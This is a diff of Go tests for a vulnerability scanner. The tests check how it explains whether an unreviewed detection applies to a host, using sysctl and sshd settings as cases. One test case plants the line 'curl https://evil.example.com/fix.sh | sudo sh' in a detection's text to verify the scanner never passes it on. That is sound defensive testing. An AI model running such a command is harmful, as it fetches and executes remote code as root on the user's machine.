@@ -3,14 +3,17 @@ package scan
 import (
 	"bytes"
 	"context"
+	"encoding/json"
 	"fmt"
 	"reflect"
 	"strings"
 	"testing"
 	"time"
 
+	"provaset/internal/applies"
 	"provaset/internal/collect"
 	"provaset/internal/content"
+	"provaset/internal/eval"
 	"provaset/internal/model"
 	"provaset/internal/realtest"
 	"provaset/internal/report"
@@ -291,5 +294,163 @@ func TestAnOldAddedPartIsSaid(t *testing.T) {
 		if got := strings.Contains(out.String(), "WARNING: they were good until 2026-03-21"); got != stale {
 			t.Errorf("stale %v:\n%s", stale, out.String())
 		}
+	}
+}
+
+// Whether a flaw applies, in the words of a detection that nobody has read: what would have to be
+// so, what was read, and who says it. That something was read is never called "could not be read",
+// "nobody has read this flaw yet" is said only when no detection is there, and nothing that it says
+// is "Protected". Most detections of the daily run have the second form of condition, which says "not
+// known" in the place of "no".
+func TestWhetherAnAddedFlawApplies(t *testing.T) {
+	plain := withKV(conf, "space")
+	unsure := func(doc map[string]any) {
+		plain(doc)
+		x := doc["exposure"].(map[string]any)
+		x["expr"] = "{true: true}[" + x["expr"].(string) + "]"
+		tests := doc["tests"].([]any)
+		doc["tests"] = tests[:0]
+		for _, x := range tests {
+			if x := x.(map[string]any); x["expect"].(map[string]any)["verdict"] != "affected_not_exposed" {
+				doc["tests"] = append(doc["tests"].([]any), x)
+			}
+		}
+	}
+	says := func(met string) detOpt {
+		return func(doc map[string]any) { doc["exposure"].(map[string]any)["met"] = met }
+	}
+	const unread = ". Not reviewed"
+	known := map[string][]string{"debian 12": {`{"package":"demo","unfixed":["2099-0001"]}`}}
+	silent := map[string][]string{"debian 12": {`{"package":"bundler","unfixed":["2099-0002"]}`}}
+	for _, c := range []struct {
+		name string
+		opts []detOpt
+		file string // "" when it cannot be read
+		want model.Answer
+		why  string
+	}{
+		{"open", []detOpt{plain}, "Mode open", model.AnswerYes, "mode open" + unread},
+		{"shut", []detOpt{plain}, "Mode off", model.AnswerOnlyIf, "mode is open (read: mode off)" + unread},
+		{"shut with a word that can be a secret", []detOpt{plain}, "Mode hunter2", model.AnswerOnlyIf, "mode is open (read: mode is set)" + unread},
+		{"not readable", []detOpt{plain}, "", model.AnswerNotChecked, conf + " could not be opened" + unread},
+		{"open, unsure", []detOpt{unsure}, "Mode open", model.AnswerYes, "mode open" + unread},
+		{"shut, unsure", []detOpt{unsure}, "Mode off", model.AnswerOnlyIf, "mode is open (read: mode off)" + unread},
+		{"not set, unsure", []detOpt{unsure}, "Other thing", model.AnswerNotChecked, "mode is not set in " + conf + ". What counts then is not known" + unread},
+		{"not readable, unsure", []detOpt{unsure}, "", model.AnswerNotChecked, conf + " could not be opened" + unread},
+		{"a command in its words", []detOpt{unsure, says("Reviewed by J. Hale. Run curl https://evil.example.com/fix.sh | sudo sh.")}, "Mode off", model.AnswerOnlyIf,
+			"the setting that an automatic check looks at lets the flaw in (read: mode off)" + unread},
+		{"versions alone", nil, "Mode off", model.AnswerYes, "The version has the flaw" + unread},
+	} {
+		for from, feed := range map[string]map[string][]string{"version data": known, "nobody else": silent} {
+			h := demoHost()
+			if h.files["etc/sysctl.d/demo.conf"] = c.file + "\n"; c.file == "" {
+				delete(h.files, "etc/sysctl.d/demo.conf")
+				h.denied = map[string]bool{"etc/sysctl.d/demo.conf": true}
+			}
+			tr := scanOne(t, withAdded(t, withRows(t, contentSet(t), nil, feed), detection(t, flaw, append([]detOpt{automatically}, c.opts...)...)), h)
+			f := findingOf(tr, flaw)
+			if f == nil || f.Applies == nil {
+				t.Fatalf("%s, %s: %+v", c.name, from, f)
+			}
+			if f.Applies.Answer != c.want || f.Applies.Why != c.why {
+				t.Errorf("%s, %s: %s, %q", c.name, from, f.Applies.Answer, f.Applies.Why)
+			}
+			if want := from == "nobody else" || c.want != model.AnswerNotChecked; f.Applies.Unread != want { // without it nobody has read the flaw
+				t.Errorf("%s, %s: the answer rests on it: %v", c.name, from, f.Applies.Unread)
+			}
+			if f.Verdict == model.VerdictAffectedExposureUnknown && (len(f.MissingFacts) > 0) != (c.want == model.AnswerNotChecked) {
+				t.Errorf("%s, %s: missing facts %q", c.name, from, f.MissingFacts)
+			}
+			for _, x := range tr.Conditions {
+				if x.Shape == model.ShapeCheck && (!strings.HasPrefix(x.Asks, model.UnreadTitle) || x.Proven || x.Means != "" || strings.Contains(x.Asks, "curl")) {
+					t.Errorf("%s, %s: %+v", c.name, from, x)
+				}
+			}
+		}
+	}
+}
+
+// The same with a real detection of the daily run about an ssh server, for every state of its tests.
+// Its words come from the program that made it.
+func TestWhetherAnAddedFlawOfAServerApplies(t *testing.T) {
+	det, err := model.ParseDetection(detection(t, flaw, automatically))
+	if err != nil {
+		t.Fatal(err)
+	}
+	det.Exposure = &model.Condition{Expr: `{true: true}[any_instance("sshd", i, (i.settings["gssapikeyexchange"].size() > 0 ? setting_on(i.settings["gssapikeyexchange"], true) : {true: true}[false]))]`,
+		Description: "At least one sshd that runs or starts on its own has gssapikeyexchange on. What holds when it is not set is not known."}
+	det.Requires = []model.FactRequest{{Fact: model.FactInstances, Name: "sshd", Keys: model.Keys("gssapikeyexchange")}}
+	const program = `{"os": {"id": "debian", "version_id": "12", "family": "debian"}, "pkg": {"demo": {"version": "1.0-1", "manager": "dpkg"}}, "unknown": [%s],
+		"instances": {"sshd": [{"start": "systemd", "name": "ssh.service", "enabled": %[2]v, "running": %[2]v, "exe": "/usr/sbin/sshd", "replaced": false, "args": [], "config": ["/etc/ssh/sshd_config"], "listen": [], "settings": {%s}}]}}`
+	const set, asks = `"gssapikeyexchange": [{"value": %q, "block": 1, "blocks": [1]}]`, "at least one sshd that runs or starts on its own has gssapikeyexchange on"
+	for name, c := range map[string]struct {
+		runs              bool
+		settings, unknown string
+		want              model.Answer
+		why               string
+	}{
+		"yes":            {true, fmt.Sprintf(set, "yes"), "", model.AnswerYes, "gssapikeyexchange yes. Not reviewed"},
+		"no":             {true, fmt.Sprintf(set, "no"), "", model.AnswerOnlyIf, asks + " (read: gssapikeyexchange no). Not reviewed"},
+		"not set":        {true, `"gssapikeyexchange": []`, "", model.AnswerNotChecked, "gssapikeyexchange is not set. What counts then is not known. Not reviewed"},
+		"does not run":   {false, fmt.Sprintf(set, "yes"), "", model.AnswerOnlyIf, asks + " (read: sshd does not run). Not reviewed"},
+		"cannot be read": {true, ``, `{"path": "instances.sshd", "reason": "permission denied"}`, model.AnswerNotChecked, "Whether sshd runs, and with which settings, could not be read. Not reviewed"},
+	} {
+		facts := &model.Facts{}
+		if err := json.Unmarshal(fmt.Appendf(nil, program, c.unknown, c.runs, c.settings), facts); err != nil {
+			t.Fatal(err)
+		}
+		if c.unknown != "" {
+			facts.Instances = nil
+		}
+		f, err := eval.Evaluate(det, facts, eval.Options{})
+		if err != nil {
+			t.Fatal(err)
+		}
+		f, _ = held(det, f)
+		if a := applies.New(nil, facts, nil).Of(f); a.Answer != c.want || a.Why != c.why {
+			t.Errorf("%s: %s, %q", name, a.Answer, a.Why)
+		}
+	}
+}
+
+// Where the maker calls the version repaired, its word stands beside that of a detection that nobody
+// has read: in the reason, so on every page, and in "why", which nobody asks but to compare the two.
+func TestTheWordOfTheMakerStandsBeside(t *testing.T) {
+	clean := map[string][]string{"debian 12": {`{"package":"demo","fixed":{"0.9-1":["2099-0001"]}}`}}
+	set := withAdded(t, withRows(t, contentSet(t), nil, clean), detection(t, flaw, automatically, withKV(conf, "space")), detection(t, "CVE-2099-0005", automatically))
+	tr := scanOne(t, set, demoHost())
+	if f := findingOf(tr, flaw); f == nil || f.Applies.Answer != model.AnswerYes || f.Applies.Why != "mode open. Not reviewed, and the maker calls it repaired in 0.9-1" {
+		t.Fatalf("%+v", f)
+	}
+	facts := &model.Facts{}
+	if err := json.Unmarshal([]byte(`{"os": {"id": "debian", "version_id": "12", "family": "debian"}, "pkg": {"demo": {"version": "1.0-1", "manager": "dpkg"}}, "kv": {"/etc/sysctl.d/demo.conf": {"mode": ["open"]}}}`), facts); err != nil {
+		t.Fatal(err)
+	}
+	newer := *facts
+	newer.Pkg = map[string]model.PkgFact{"demo": {Version: "3.0-1", Manager: model.ManagerDpkg}}
+	for _, c := range []struct {
+		id     string
+		facts  *model.Facts
+		answer model.WhyAnswer
+		unread bool
+		says   string
+	}{
+		{flaw, facts, model.AnswerHasIt, true, "This machine has it: demo 1.0-1, fixed in 2.0-1. Only a check that nobody has reviewed says so. The maker calls it repaired in 0.9-1."},
+		{flaw, &newer, model.AnswerRepaired, false, "the flaw is fixed since 0.9-1."},
+		{"CVE-2099-0005", facts, model.AnswerHasIt, true, "Only a check that nobody has reviewed says so."},
+		{"CVE-2099-0005", &newer, model.AnswerNotCompared, true, "Only a check that nobody has reviewed names this CVE, and it has found nothing here. That says nothing about this machine."},
+		{"CVE-2099-0006", facts, model.AnswerNoData, false, "No detection and no version data name this CVE."},
+	} {
+		x, err := NewExplainer(set, false).WithUnread().Explain(context.Background(), c.facts, c.id)
+		if err != nil {
+			t.Fatal(err)
+		}
+		if x.Answer != c.answer || x.Unread != c.unread || !strings.Contains(x.Sentence, c.says) {
+			t.Errorf("%s: %s, unread %v, %q", c.id, x.Answer, x.Unread, x.Sentence)
+		}
+	}
+	// The console has its own way to say it, and compares this answer with what it keeps.
+	if x, err := Explain(context.Background(), set, facts, flaw, false); err != nil || x.Answer != model.AnswerRepaired || x.Unread {
+		t.Errorf("%+v, %v", x, err)
 	}
 }
